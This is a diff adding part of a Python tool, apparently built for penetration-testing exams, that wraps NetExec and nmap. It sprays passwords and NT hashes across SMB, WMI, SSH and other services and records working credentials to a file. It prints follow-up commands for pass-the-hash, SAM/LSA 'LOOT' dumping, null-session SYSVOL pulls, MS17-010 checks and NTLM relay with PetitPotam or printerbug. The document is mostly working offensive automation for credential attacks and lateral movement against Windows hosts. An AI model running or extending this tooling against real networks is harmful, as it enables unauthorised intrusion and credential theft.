+                            ) -> list[tuple[str, list[tuple[str,str]]]]:
+    """[(PROTO header, [(label, cmd), ...]), ...] for every protocol a cred worked on."""
+    if not result.successes:
+        return []
+    ip = result.real_ip or result.target
+
+    def sort_key(s: Success) -> tuple[int,int]:
+        try: return (ALL_PROTOCOLS.index(s.protocol), int(s.local_auth))
+        except ValueError: return (len(ALL_PROTOCOLS), int(s.local_auth))
+
+    # SMB and WMI settle the admin question for real; when they said "plain
+    # user" the ssh "admin or not?" step has already been answered.
+    not_admin = {s.user.lower() for s in result.successes
+                 if s.protocol in ("smb", "wmi") and s.user and not s.is_admin}
+    not_admin -= {s.user.lower() for s in result.successes
+                  if s.protocol in ("smb", "wmi") and s.user and s.is_admin}
+    seen: set[tuple[str,AuthType]] = set()
+    blocks: list[tuple[str,list[tuple[str,str]]]] = []
+    for s in sorted(result.successes, key=sort_key):
+        k = (s.protocol, s.auth_type)
+        if k in seen: continue
+        seen.add(k)
+        try:
+            entries = build_suggestions(s, ip=ip, hostname=result.hostname,
+                                        is_dc=result.is_dc, extra_hash=extra_hash)
+            if s.user and s.user.lower() in not_admin:
+                entries = [e for e in entries if not e[0].startswith("admin or not?")]
+        except Exception as exc:
+            entries = [("error", f"# builder failed: {exc}")]
+        if entries:
+            hdr = s.protocol.upper()
+            if s.auth_type == AuthType.HASH:      hdr += "/PtH"
+            elif s.auth_type == AuthType.KERBEROS: hdr += "/Kerberos"
+            blocks.append((hdr, entries))
+    return blocks
+
+
+def print_suggested_commands(result: TargetResult, extra_hash: str|None) -> None:
+    """Kept for callers; the host block prints the same thing under NEXT."""
+    blocks = build_suggestion_blocks(result, extra_hash)
+    if blocks:
+        _section("NEXT: USE THE CREDS", f"{result.hostname or result.target}")
+        _print_cmd_blocks(blocks)
+
+
+# ─── Host block layout ─────────────────────────────────────────────────
+# One ruled banner per section, so the eye finds PORTS / LOGINS / NEXT
+# without reading. One blank line between sections, none inside.
+
+def _section(title: str, sub: str = "") -> None:
+    plain = f" {title} " + (f"·  {sub} " if sub else "")
+    fill  = max(4, _SEP_W - len(plain) - 2)
+    text  = f"{CYAN}{BOLD} {title} {RESET}" + (f"{DIM}·  {sub} {RESET}" if sub else "")
+    print(f"\n{CYAN}──{RESET}{text}{CYAN}{'─' * fill}{RESET}", flush=True)
+
+
+_FACT_RE = re.compile(r"\s*\((name|domain|signing|SMBv1|Null Auth|NTLM):\s*([^)]*)\)", re.I)
+
+def _host_facts(info: str) -> tuple[str, str]:
+    """'Windows 10 ... (name:MS01) (domain:x) (signing:True) (SMBv1:None)'
+    -> ('Windows 10 ...', 'domain x · signing on · SMBv1 off')"""
+    facts: list[str] = []
+    for k, v in _FACT_RE.findall(info or ""):
+        k, v = k.lower(), v.strip()
+        if k == "name" or not v:
+            continue                      # name is in the header; skip empty values
+        if k == "domain":
+            facts.append(f"domain {v}")
+        elif k == "signing":
+            facts.append("signing " + ("on" if v.lower() == "true" else "OFF" if v.lower() == "false" else v))
+        elif k == "smbv1":
+            facts.append("SMBv1 " + ("ON" if v.lower() == "true" else "off" if v.lower() in ("false", "none") else v))
+        elif k == "null auth":
+            facts.append("null session " + ("ALLOWED" if v.lower() == "true" else "no"))
+        else:
+            facts.append(f"{k} {v}")
+    os_text = _FACT_RE.sub("", info or "").strip()
+    if os_text.lower() in ("none", "unknown", "windows"):
+        os_text = ""                      # nxc's placeholder when the OS is unreadable
+    return os_text, " · ".join(facts)
+
+
+def _collapse_ports(ports: list[tuple[int,str,str]]) -> list[tuple[str,str,str]]:
+    """Fold a run of ephemeral ports (>= 49152) with the same service and
+    version into one row: eight msrpc lines said one thing."""
+    out: list[tuple[str,str,str]] = []
+    i = 0
+    while i < len(ports):
+        p, svc, ver = ports[i]
+        j = i
+        while (j + 1 < len(ports) and ports[j+1][0] >= 49152 and p >= 49152
+               and ports[j+1][1] == svc and ports[j+1][2] == ver):
+            j += 1
+        if j - i >= 2:
+            out.append((f"{p}-{ports[j][0]}", svc, f"{ver}  ({j - i + 1} ports)".strip()))
+        else:
+            for k in range(i, j + 1):
+                out.append((str(ports[k][0]), ports[k][1], ports[k][2]))
+        i = j + 1
+    return out
+
+
+def _print_cmd_blocks(blocks: list[tuple[str, list[tuple[str,str]]]]) -> None:
+    for hdr, entries in blocks:
+        print(f"  {BOLD}{hdr}{RESET}", flush=True)
+        for label, cmd in entries:
+            print(f"    {ORANGE}# {label}{RESET}", flush=True)
+            for ln in cmd.split("\n"):
+                print(f"      {ln.strip()}", flush=True)
+
+
+def _print_port_hints(hints: list[tuple[int|str, str]]) -> None:
+    for port, hint in hints:
+        label, cmds = _split_hint(hint)
+        head = f"  {ORANGE}{str(port):<7}{RESET}"
+        if label and (len(cmds) > 1 or len(cmds[0]) > 70):
+            print(f"{head}{ORANGE}{label}{RESET}", flush=True)
+            for c in cmds:
+                print(f"         {c}", flush=True)
+        else:
+            print(f"{head}{(label + ': ') if label else ''}{'  '.join(cmds)}", flush=True)
+
+
+def print_target_block(result: TargetResult, extra_hash: str|None,
+                       verbose: bool) -> None:
+    ip   = result.real_ip or result.target
+    host = result.hostname or result.target
+
+    has_hits   = bool(result.successes or result.guests or result.anon_smb)
+    has_errors = any(m == "[!]" for lines in result.protocol_lines.values() for m, _ in lines)
+    has_info   = any(m == "[*]" for lines in result.protocol_lines.values() for m, _ in lines)
+    if (not has_hits and not has_errors and not has_info
+            and not result.nmap_ports and not verbose):
+        return
+
+    # ── HOST ────────────────────────────────────────────────────────────
+    print(f"\n\n{BOLD}{CYAN}{'━' * _SEP_W}{RESET}", flush=True)
+    os_text, facts = _host_facts(result.target_info)
+    if result.domain and "domain " in facts:
+        facts = re.sub(r"domain \S+", f"domain {result.domain}", facts)
+    is_dc = result.is_dc or any(p == 88 for p, _, _ in result.nmap_ports)
+    dc = f"  {RED}{BOLD}[DC]{RESET}" if is_dc else ""
+    line = f" {BOLD}{host}{RESET}  {ip}"
+    if os_text: line += f"  {os_text}"
+    if facts:   line += f"  {DIM}{facts}{RESET}"
+    print(line + dc, flush=True)
+    print(f"{BOLD}{CYAN}{'━' * _SEP_W}{RESET}", flush=True)
+
+    # ── PORTS ───────────────────────────────────────────────────────────
+    if result.nmap_ports:
+        rows = _collapse_ports(result.nmap_ports)
+        _section(f"PORTS ({len(result.nmap_ports)})", "tcp, from nmap")
+        for port, svc, ver in rows:
+            line = f"  {GREEN}{port:>11}{RESET}  {svc:<13}"
+            if ver: line += f" {DIM}{ver}{RESET}"
+            print(line.rstrip(), flush=True)
+
+    # ── NOTABLE ─────────────────────────────────────────────────────────
+    info  = result.target_info or ""
+    notes: list[tuple[str, str]] = []
+    if "SMBv1:True" in info:
+        notes.append(("SMBv1 enabled (legacy)",
+                      f"check MS17-010: nxc smb {ip} -M ms17-010  (verify before trusting)"))
+    if "Null Auth:True" in info or (result.anon_smb and result.successes):
+        notes.append(("null session allowed",
+                      f"anyone can enumerate: nxc smb {ip} -u '' -p '' --shares --users --rid-brute"))
+    if "signing:False" in info:
+        notes.append(("SMB signing not required",
+                      "relay candidate: ntlmrelayx with a coercion (PetitPotam/printerbug)"))
+    errors = [(proto.upper(), msg) for key, lines in result.protocol_lines.items()
+              for marker, msg in lines if marker == "[!]"
+              for proto in [key.split("-", 1)[0]]]
+    if notes or errors:
+        _section("NOTABLE", "worth a look, not proven vulnerable")
+        for what, how in notes:
+            print(f"  {YELLOW}# {what}{RESET}", flush=True)
+            print(f"    {how}", flush=True)
+        for proto, msg in errors:
+            print(f"  {YELLOW}[!]{RESET} {proto} {msg}", flush=True)
+
+    # ── LOGINS ──────────────────────────────────────────────────────────
+    def sort_key(s: Success) -> tuple[int,int]:
+        try: return (ALL_PROTOCOLS.index(s.protocol), int(s.local_auth))
+        except ValueError: return (len(ALL_PROTOCOLS), int(s.local_auth))
+
+    hits = sorted(result.successes, key=sort_key)
+    won_users = {s.user.lower() for s in result.successes if s.user}
+    dead: dict[str, dict] = {}
+    for key, lines in result.protocol_lines.items():
+        proto = key.split("-", 1)[0]
+        for marker, msg in lines:
+            if marker != "[-]":
+                continue
+            user = msg.split(":", 1)[0].split("\\")[-1].strip()
+            if not user:
+                continue
+            rec = dead.setdefault(user, {"protos": set(), "reasons": set()})
+            rec["protos"].add(proto)
+            rm = re.search(r"\b[A-Z]{2,}(?:_[A-Z0-9]+)+\b", msg)
+            if rm:
+                rec["reasons"].add(rm.group(0))
+    dead = {u: r for u, r in dead.items() if u.lower() not in won_users}
+
+    if hits or dead or result.guests:
+        secrets = {s.secret for s in hits if s.secret}
+        one = next(iter(secrets)) if len(secrets) == 1 else ""
+        sub = (f"password {one}" if one and not any(s.is_hash for s in hits)
+               else f"hash {one}" if one else "")
+        _section("LOGINS", sub)
+        # one row per protocol: who it was, where, what it gives you
+        # What SMB and WMI said about each account. Those two protocols test
+        # admin rights for real (admin shares, DCOM); ssh's "with UAC" is a guess.
+        verdict_by_user: dict[str, bool] = {}
+        for s in hits:
+            if s.protocol in ("smb", "wmi") and s.user:
+                verdict_by_user[s.user.lower()] = verdict_by_user.get(s.user.lower(), False) or s.is_admin
+        rows = []
+        for s in hits:
+            scope = s.scope
+            who = (f"{s.domain}\\{s.user}" if s.domain and scope == "domain" else s.user or "?")
+            if scope == "local" and s.protocol in WINDOWS_PROTOS:
+                who += " (local)"
+            if not one and s.secret:
+                who += f":{s.secret}"
+            col, label = privilege_label(s.is_guest, s.is_admin, result.is_dc,
+                                         scope == "local", s.protocol, s.raw_message)
+            label = label.strip("[]")
+            if (s.protocol == "ssh" and s.is_admin and "with uac" in (s.raw_message or "").lower()
+                    and s.user and verdict_by_user.get(s.user.lower()) is False):
+                col, label = MAGENTA + BOLD, "SHELL · user, not admin (SMB and WMI agree; ignore nxc's UAC guess)"
+            auth = s.auth_type.value if s.auth_type != AuthType.PASSWORD else ""
+            if auth: who += f"  ({auth})"
+            rows.append((s.protocol.upper(), PROTOCOL_PORTS.get(s.protocol, 0), who, col, label, s.raw_message))
+        w_who = min(max((len(r[2]) for r in rows), default=10), 44)
+        any_flag = any("pwn3d" in (r[5] or "").lower() for r in rows)
+        for proto, port, who, col, label, raw in rows:
+            flag = ("Pwn3d!" if "pwn3d" in (raw or "").lower() else "") if any_flag else ""
+            flagcol = f"{GREEN}{BOLD}{flag:<7}{RESET} " if any_flag else ""
+            lead = (f"  {GREEN}[+]{RESET} {proto:<6}{(str(port) if port else ''):>5}  {who:<{w_who}}  {flagcol}")
+            indent = 3 + 1 + 6 + 5 + 2 + w_who + 2 + (8 if any_flag else 0) + 1
+            wrapped = _wrap(label, indent=indent)
+            print(f"{lead}{col}{wrapped[0].lstrip()}{RESET}", flush=True)
+            for ln in wrapped[1:]:
+                print(f"{col}{ln}{RESET}", flush=True)
+            if verbose:
+                print(f"{' ' * indent}{DIM}{raw}{RESET}", flush=True)
+        for user, rec in dead.items():
+            protos = ", ".join(p for p in ALL_PROTOCOLS if p in rec["protos"])
+            reason = " / ".join(sorted(rec["reasons"])) if rec["reasons"] else "rejected"
+            print(f"  {RED}[-]{RESET} {user} — no auth on {protos} ({reason})", flush=True)
+        for s in result.guests:
+            print(f"  {YELLOW}[!]{RESET} guest mapping: {s.raw_message}"
+                  f"{' (local)' if s.local_auth else ''}  {DIM}bad user, not real auth{RESET}", flush=True)
+
+    # ── SHARES / LOOT ───────────────────────────────────────────────────
+    if result.share_lines:
+        _section("SHARES", "with the cred that worked")
+        for line in result.share_lines:
+            print(f"  {line}", flush=True)
+    if result.cred_enum:
+        for label, lines in result.cred_enum:
+            loot = "SAM" in label or "LSA" in label or "GPP" in label or "hash" in label.lower()
+            title = ("LOOT: " if loot else "") + label.upper()
+            sub = ("crack or pass these" if loot else
+                   "with the cred that worked" if "share" in label.lower() else f"{len(lines)} lines")
+            _section(title, sub)
+            for ln in lines[:60]:
+                print(f"  {hl_hash(ln)}", flush=True)
+
+    # ── BANNERS (verbose only: the host line already carries them) ─────
+    if verbose:
+        banners: dict[str, list[str]] = {}
+        for proto in ALL_PROTOCOLS:
+            for scope in (False, True):
+                lines = result.protocol_lines.get(f"{proto}-{'local' if scope else 'domain'}")
+                for marker, msg in (lines or []):
+                    if marker == "[*]":
+                        who = proto.upper() + ("/local" if scope else "")
+                        banners.setdefault(msg, [])
+                        if who not in banners[msg]: banners[msg].append(who)
+                    elif marker == "[-]":
+                        print(f"  {RED}[-]{RESET} {proto.upper()} {msg}", flush=True)
+        if banners:
+            _section("BANNERS", "what each protocol said")
+            for msg, protos in banners.items():
+                print(f"  {DIM}{', '.join(protos):<26}{RESET} {msg}", flush=True)
+
+    # ── NEXT ────────────────────────────────────────────────────────────
+    blocks = build_suggestion_blocks(result, extra_hash)
+    if blocks:
+        _section("NEXT: USE THE CREDS", "what the logins above let you run")
+        _print_cmd_blocks(blocks)
+
+    if result.nmap_ports:
+        authed_ports = {PROTOCOL_PORTS[s.protocol] for s in result.successes if s.protocol in PROTOCOL_PORTS}
+        if any(s.protocol == "smb" for s in result.successes):
+            authed_ports |= {139, 445}
+        hints = [(p, PORT_HINTS[p] if p in PORT_HINTS
+                  else web_hint(p, tls=("ssl" in svc or "https" in svc)))
+                 for p, svc, _ in result.nmap_ports
+                 if p not in authed_ports and (p in PORT_HINTS or "http" in (svc or "").lower())]
+        if hints:
+            win = next((s for s in result.successes if not s.is_guest), None)
+            dom = result.domain or "<domain>"
+            usr = (win.user if win else "") or "<user>"
+            pw  = (win.secret if (win and not win.is_hash) else "") or "<pass>"
+            fill = lambda h: (h.replace("{ip}", ip).replace("{domain}", dom)
+                               .replace("{user}", usr).replace("{pass}", pw))
+            _section("NEXT: UNCRACKED PORTS", "recon on what no cred opened")
+            _print_port_hints([(p, fill(h)) for p, h in hints])
+
+    if result.anon_smb and not result.successes:
+        _section("NEXT: NULL SESSION", "SMB answers without a password")
+        _print_cmd_blocks([("SMB", [
+            ("list shares",           f"smbclient -L //{ip} -N"),
+            ("connect to a share",    f"smbclient //{ip}/<SHARE> -N"),
+            ("enum4linux-ng",         f"enum4linux-ng -A {ip}"),
+            ("nxc shares",            f"nxc smb {ip} -u '' -p '' --shares"),
+            ("recursive pull SYSVOL", f"smbclient //{ip}/SYSVOL -N -c 'recurse ON; prompt OFF; mget *'"),
+        ])])
+    print(flush=True)
+
+
+# ─── Input handling ────────────────────────────────────────────────────
+def read_value_or_file(source: str) -> list[str]:
+    if os.path.isfile(source):
+        try:
+            with open(source) as f:
+                return [l.strip() for l in f if l.strip()]
+        except OSError as exc:
+            raise ValueError(f"Cannot read '{source}': {exc}") from exc
+    return [source]
+
+# A valid nxc -H value is the 32-char NT hash (or LM:NT). Anything else is
+# a PHC-style string nxc will immediately reject: in secretsdump output the
+# common sources of confusion are $DCC2$... (crack with hashcat -m 2100) and
+# $krb5*$... (AS-REP/kerberoast tickets, -m 18200/13100). Spraying one wastes
+# a round AND records a failed-login event on the target - so we drop them
+# with a hashcat hint before they reach nxc.
+_UNSPRAYABLE_PREFIXES = (
+    ("$DCC2$",  "DCC2 (cached domain logon): crack with hashcat -m 2100"),
+    ("$krb5asrep$", "AS-REP roast: crack with hashcat -m 18200"),
+    ("$krb5tgs$",   "Kerberoast ticket: crack with hashcat -m 13100"),
+    ("$krb5pa$",    "Kerberos pre-auth timestamp: crack with hashcat -m 7500"),
+    ("$NT$",        "John-formatted NT hash: strip the $NT$ prefix and pass the 32-char hex"),
+)
+_NT_HASH_RE = re.compile(r"^[0-9a-fA-F]{32}(:[0-9a-fA-F]{32})?$")
+
+def _filter_sprayable_hashes(hashes: list[str]) -> tuple[list[str], list[str]]:
+    """Return (sprayable, rejections). A rejection is one explanatory line per
+    hash that nxc cannot consume."""
+    ok, rejected = [], []
+    for h in hashes:
+        hl = h.strip()
+        if not hl:
+            continue
+        matched = False
+        for pref, hint in _UNSPRAYABLE_PREFIXES:
+            if hl.lower().startswith(pref.lower()):
+                rejected.append(f"{hl[:60]}{'...' if len(hl) > 60 else ''}  →  {hint}")
+                matched = True
+                break
+        if matched:
+            continue
+        if not _NT_HASH_RE.match(hl):
+            rejected.append(f"{hl[:60]}{'...' if len(hl) > 60 else ''}  →  not an NT hash (expected 32 hex chars or LM:NT)")
+            continue
+        ok.append(hl)
+    return ok, rejected
+
+def _filter_sprayable_users(users: list[str]) -> tuple[list[str], int]:
+    """Drop autologon placeholders (lines starting with '?' are the sentinel
+    secretsdump writes when the policy records the hash but masks the user)."""
+    ok = [u for u in users if not u.lstrip().startswith("?")]
+    return ok, len(users) - len(ok)
+
+def _expand_single(spec: str, max_hosts: int) -> list[str]:
+    """Expand one target spec: CIDR, dash-range (1.2.3.4-6), or plain host."""
+    if "/" in spec:
+        try:
+            net = ipaddress.ip_network(spec, strict=False)
+        except ValueError:
+            return [spec]
+        if net.num_addresses > max_hosts:
+            raise ValueError(f"{spec} expands to {net.num_addresses} hosts "
+                             f"(cap: {max_hosts}). Use --max-cidr-hosts.")
+        hosts = ([net.network_address] if net.num_addresses == 1
+                 else list(net.hosts()))
+        return [str(h) for h in hosts]
+    m = re.match(r'^(\d{1,3}\.\d{1,3}\.\d{1,3}\.)(\d{1,3})-(\d{1,3})$', spec)
+    if m:
+        prefix, start, end = m.group(1), int(m.group(2)), int(m.group(3))
+        if start > end or end > 255:
+            raise ValueError(f"Invalid range: {spec}")
+        count = end - start + 1
+        if count > max_hosts:
+            raise ValueError(f"{spec} expands to {count} hosts "
+                             f"(cap: {max_hosts}). Use --max-cidr-hosts.")
+        return [f"{prefix}{i}" for i in range(start, end + 1)]
+    return [spec]
+
+
+def expand_targets(specs: Iterable[str], max_hosts: int) -> list[str]:
+    out: list[str] = []; seen: set[str] = set()
+    for raw in specs:
+        for chunk in raw.split(","):
+            spec = chunk.strip()
+            if not spec: continue
+            for addr in _expand_single(spec, max_hosts):
+                if addr not in seen: seen.add(addr); out.append(addr)
+    return out
+
+def parse_protocol_list(spec: str|None) -> list[str]:
+    if not spec: return list(ALL_PROTOCOLS)
+    items   = {s.strip().lower() for s in spec.split(",") if s.strip()}
+    unknown = items - set(ALL_PROTOCOLS)
+    if unknown:
+        raise ValueError(f"Unknown protocol(s): {', '.join(sorted(unknown))}. "
+                         f"Valid: {', '.join(ALL_PROTOCOLS)}")
+    return [p for p in ALL_PROTOCOLS if p in items]
+
+
+# ─── Port probe ────────────────────────────────────────────────────────
+def tcp_probe(host: str, port: int) -> bool:
+    try:
+        with socket.create_connection((host, port), timeout=PORT_PROBE_TIMEOUT):
+            return True
+    except (OSError, socket.timeout):
+        return False
+
+def probe_protocols(host: str, protos: list[str]) -> list[str]:
+    open_set: set[str] = set()
+    with ThreadPoolExecutor(max_workers=10) as pool:
+        futs = {pool.submit(tcp_probe, host, PROTOCOL_PORTS[p]): p for p in protos}
+        for f in as_completed(futs):
+            try:
+                if f.result(): open_set.add(futs[f])
+            except Exception: pass
+    return [p for p in protos if p in open_set]
+
+
+# ─── Credential / script file output ───────────────────────────────────
+CREDS_HEADER = (
+    "# nxc3 valid credentials\n"
+    "# target\tprotocol\tscope\tdomain\tuser\tauth_type\tsecret\tprivilege\ttimestamp\n"
+)
+
+def append_creds(path: str, result: TargetResult) -> None:
+    if not result.successes: return
+    is_new = not os.path.exists(path)
+    now    = datetime.now().isoformat(timespec="seconds")
+    with open(path, "a") as f:
+        if is_new: f.write(CREDS_HEADER)
+        for s in result.successes:
+            f.write("\t".join([
+                result.real_ip or result.target,
+                s.protocol, s.scope,
+                s.domain or "-", s.user,
+                s.auth_type.value, s.secret,
+                "admin" if s.is_admin else "user",
+                now,
+            ]) + "\n")
+
+
+# ─── Orchestrator ──────────────────────────────────────────────────────
+class NxcPlus:
+    def __init__(self, *, targets, users, passwords, hashes, kerberos,
+                 protocols, log_file, creds_file, json_out, save_file, script_file,
+                 workers, target_workers, quiet, verbose, debug, no_port_probe, extra_hash,
+                 spray, spray_delay, auto_enum, timeout_skip, deleg=True,
+                 domain=None,
+                 nmap=True, nmap_full=True, nmap_top=1000, nmap_rate=5000,
+                 nmap_timeout=300, nmap_portlist=""):
+        self.nmap_portlist = nmap_portlist
+        self.nmap         = nmap
+        self.nmap_full    = nmap_full
+        self.nmap_top     = nmap_top
+        self.nmap_rate    = nmap_rate
+        self.nmap_timeout = nmap_timeout
+        self.targets      = targets
+        self.users        = users
+        self.passwords    = passwords
+        self.hashes       = hashes
+        self.kerberos     = kerberos
+        self.protocols    = protocols
+        self.log_file     = log_file
+        self.creds_file   = creds_file
+        self.json_out     = json_out
+        self.save_file    = save_file
+        self.script_file  = script_file
+        self.workers      = workers
+        self.target_workers = max(1, target_workers)
+        self.quiet        = quiet
+        self.verbose      = verbose
+        self.debug        = debug
+        self.no_port_probe = no_port_probe
+        self.extra_hash   = extra_hash
+        self.spray        = spray
+        self.spray_delay  = spray_delay
+        self.auto_enum    = auto_enum
+        self.timeout_skip = timeout_skip
+        self.deleg        = deleg
+        self.domain       = domain
+
+        self.creds = self._build_creds()
+        # No creds = pure recon mode (discover + nmap only, no auth testing)
+        self.recon_only = not self.creds
+
+        self._stop        = threading.Event()
+        self._procs_lock  = threading.Lock()
+        self._procs: set[subprocess.Popen] = set()
+        self._progress_lock = threading.Lock()
+        self._done = self._total = self._scan_done = 0
+        self._scan_total = len(targets)
+        self._current_proto = ""
+        self.identity_lock = threading.Lock()
+        self._reuse_pivots: list = []
+        self._spin_frames = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
+        self._spin_i = 0
+        self._scan_start = 0.0
+        self._phase = ""                 # what's happening now (module/proto label)
+        self._hb_run = threading.Event()
+        self._hb_pause = False           # silence spinner during spray-delay countdown
+        self._hb_thread: threading.Thread | None = None
+        self._nmap_pool = ThreadPoolExecutor(max_workers=max(1, self.target_workers))
+        # One nmap per host, shared across spray rounds and target workers.
+        # Without this, _run_spray's R rounds × T targets issued R·T full scans
+        # against the same T hosts. The Future is submitted once, then every
+        # later caller awaits the same result. See _scan_target.
+        self._nmap_futures: dict[str, Future] = {}
+        self._nmap_futures_lock = threading.Lock()
+
+    def _build_creds(self) -> list[Cred]:
+        if self.kerberos:
+            return [Cred(u, "", AuthType.KERBEROS) for u in self.users]
+        pairs: list[Cred] = []
+        pairs += [Cred(u, p, AuthType.PASSWORD) for u in self.users for p in self.passwords]
+        pairs += [Cred(u, h, AuthType.HASH)     for u in self.users for h in self.hashes]
+        return pairs
+
+    def cancel(self) -> None:
+        self._stop.set()
+        with self._procs_lock:
+            for proc in list(self._procs):
+                try: proc.terminate()
+                except OSError: pass
+
+    # ── progress ──────────────────────────────────────────────────────
+    @staticmethod
+    def _bar(done: int, total: int, width: int) -> str:
+        if total <= 0: return "░" * width
+        filled = int(width * done / total)
+        return "█" * filled + "░" * (width - filled)
+
+    def _redraw(self) -> None:
+        spin = self._spin_frames[self._spin_i % len(self._spin_frames)]
+        overall = ""
+        if self._scan_total > 1:
+            ob = self._bar(self._scan_done, self._scan_total, 20)
+            overall = f"{DIM}{ob}{RESET} {self._scan_done}/{self._scan_total} hosts"
+        current = ""
+        phase = self._phase or self._current_proto
+        if self._total > 0:
+            tb = self._bar(self._done, self._total, 15)
+            label = f"  {phase}" if phase else ""
+            current = (f"  {DIM}│{RESET}  {DIM}{tb} "
+                       f"{self._done}/{self._total} protos{label}{RESET}")
+        elif phase:
+            current = f"  {DIM}│{RESET} {phase}"
+        # elapsed timer — when a host takes ages, this keeps climbing so it's
+        # obvious work is still happening and nothing is hung.
+        elapsed = ""
+        if self._scan_start:
+            secs = int(time.time() - self._scan_start)
+            if secs >= 3:
+                elapsed = f"  {DIM}· {secs}s{RESET}"
+        if not overall and not current and not self._hb_run.is_set():
+            return
+        sys.stderr.write(f"\r\033[K  {CYAN}{spin}{RESET} {overall}{current}{elapsed}  ")
+        sys.stderr.flush()
+
+    def _heartbeat(self) -> None:
+        """Keep the spinner turning while a host is being worked, even during a
+        long blocking nxc call (SAM/LSA dump, module), so it never looks frozen."""
+        if self.quiet or not sys.stderr.isatty():
+            return
+        while self._hb_run.is_set() and not self._stop.is_set():
+            if not self._hb_pause:
+                with self._progress_lock:
+                    self._spin_i += 1
+                    self._redraw()
+            time.sleep(0.4)
+
+    def _start_heartbeat(self) -> None:
+        if self.quiet or not sys.stderr.isatty() or self._hb_run.is_set():
+            return
+        self._scan_start = time.time()
+        self._hb_run.set()
+        self._hb_thread = threading.Thread(target=self._heartbeat, daemon=True)
+        self._hb_thread.start()
+
+    def _stop_heartbeat(self) -> None:
+        self._hb_run.clear()
+        if self._hb_thread:
+            self._hb_thread.join(timeout=1)
+            self._hb_thread = None
+        self._clear_progress()
+
+    def _tick(self, n: int = 1) -> None:
+        with self._progress_lock:
+            self._done += n; self._redraw()
+
+    def _clear_progress(self) -> None:
+        sys.stderr.write("\r\033[K"); sys.stderr.flush()
+
+    def _spin_nmap(self, future, ip: str) -> None:
+        """Show a spinner while the background nmap scan finishes, so it doesn't
+        look frozen after the fast nxc protocol pass."""
+        if self.quiet or not sys.stderr.isatty():
+            return
+        frames = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
+        i = 0
+        scope = (f"port {self.nmap_portlist}" if self.nmap_portlist
+                 else "all 65535 ports" if self.nmap_full else f"top {self.nmap_top} ports")
+        if self._tunneled(ip):
+            scope += " · via tunnel, gentler timing"
+        while not future.done() and not self._stop.is_set():
+            with self._progress_lock:
+                sys.stderr.write(
+                    f"\r\033[K  {CYAN}[*]{RESET} {frames[i % len(frames)]} "
+                    f"nmap service scan {ip} ({scope}) — this is the slow part, hang on…")
+                sys.stderr.flush()
+            time.sleep(0.15); i += 1
+        self._clear_progress()
+
+    def _say(self, proto, ip, port, host, marker, msg, block_key: str = "") -> None:
+        with self._progress_lock:
+            self._clear_progress()
+            self._redraw()
+
+    # ── subprocess ────────────────────────────────────────────────────
+    def _run_proc(self, cmd: list[str], timeout: float) -> tuple[str,str,bool]:
+        if self._stop.is_set(): raise InterruptedError()
+        try:
+            proc = subprocess.Popen(cmd, stdout=subprocess.PIPE,
+                                    stderr=subprocess.PIPE, text=True)
+        except FileNotFoundError as exc:
+            return "", f"executable not found: {exc.filename}", False
+        with self._procs_lock: self._procs.add(proc)
+        try:
+            try:
+                out, err = proc.communicate(timeout=timeout)
+                return out or "", err or "", False
+            except subprocess.TimeoutExpired:
+                proc.kill()
+                try: proc.communicate(timeout=2)
+                except subprocess.TimeoutExpired: pass
+                return "", "", True
+        finally:
+            with self._procs_lock: self._procs.discard(proc)
+
+    def _nxc_cmd(self, proto, target, cred, local_auth) -> list[str]:
+        cmd = ["nxc", proto, target, "-u", cred.user]
+        if cred.is_kerberos: cmd.append("--use-kcache")
+        elif cred.is_hash:   cmd.extend(["-H", cred.secret])
+        else:                cmd.extend(["-p", cred.secret])
+        if self.domain and not local_auth and proto not in NO_SCOPE_FLAGS:
+            cmd.extend(["-d", self.domain])
+        if local_auth and proto not in NO_SCOPE_FLAGS:
+            cmd.append("--local-auth")
+        cmd.extend(["--timeout", str(NETEXEC_TIMEOUT), "--log", self.log_file])
+        return cmd
+
+    @staticmethod
+    def _parse_nmap_grep(text: str) -> dict[int, tuple[str, str]]:
+        """Parse nmap -oG 'Ports:' lines -> {port: (service, version)}."""
+        out: dict[int, tuple[str, str]] = {}
+        for line in text.splitlines():
+            if "Ports:" not in line:
+                continue
+            seg = line.split("Ports:", 1)[1]
+            for item in seg.split(","):
+                parts = item.strip().split("/")
+                if len(parts) >= 5 and parts[1] == "open" and parts[2] == "tcp":
+                    try: port = int(parts[0])
+                    except ValueError: continue
+                    name = parts[4] or "?"
+                    ver  = (parts[6] if len(parts) > 6 else "").strip()
+                    out[port] = (name, ver)
+        return out
+
+    @staticmethod
+    def _tunneled(ip: str) -> bool:
+        """True when the kernel routes to ip through a PIVOT tunnel - ligolo,
+        tun1+, tap, wg, ppp - but NOT the exam VPN on tun0 and NOT a direct
+        LAN interface. A pivot tunnel adds latency and packet loss, so nmap
+        there needs gentler timing and retries than a fast local scan."""
+        dev, _ = _route_to(ip)
+        return _is_pivot_dev(dev)
+
+    def _nmap_scan(self, ip: str) -> list[tuple[int, str, str]]:
+        """Service scan. Default: all 65535 TCP ports in two stages (find the
+        open ones fast, then -sV only those). --quick: nmap's top ports only.
+
+        Through a pivot tunnel (ligolo) the link is lossy, so switch to -T3
+        with retries and drop --min-rate (a forced send floor just bleeds
+        packets over a tunnel). Direct-LAN targets keep the fast -T4 path.
+        """
+        tunneled = self._tunneled(ip)
+        timing = ["-T3", "--max-retries", "2"] if tunneled else ["-T4"]
+        # --min-rate only on a direct LAN with a bounded sweep: it forces a
+        # send floor that drops packets over a tunnel, and is already unsafe
+        # on a wide direct scan.
+        def with_rate(cmd, allow_rate):
+            if allow_rate and not tunneled:
+                i = cmd.index("-oG")  # insert flags before the output flags
+                cmd[i-1:i-1] = ["--min-rate", str(self.nmap_rate)]
+            return cmd
+        if self.nmap_portlist:
+            # --ports: service-scan exactly the ports asked for
+            c = ["nmap", "-Pn", "--open", "-sV", "-p", self.nmap_portlist, *timing, ip, "-oG", "-"]
+            so, _, t = self._run_proc(c, self.nmap_timeout)
+            if t: return []
+            svc = self._parse_nmap_grep(so)
+        elif self.nmap_full:
+            c1 = with_rate(["nmap", "-Pn", "--open", "-p-", *timing, ip, "-oG", "-"], True)
+            so1, _, t1 = self._run_proc(c1, self.nmap_timeout)
+            if t1: return []
+            ports = sorted(self._parse_nmap_grep(so1).keys())
+            if not ports: return []
+            c2 = ["nmap", "-Pn", "-sV", "-p", ",".join(map(str, ports)), *timing, ip, "-oG", "-"]
+            so2, _, t2 = self._run_proc(c2, self.nmap_timeout)
+            svc = self._parse_nmap_grep(so2 if not t2 else so1)
+        else:
+            # --min-rate paired with -sV --top-ports N drops packets when N is
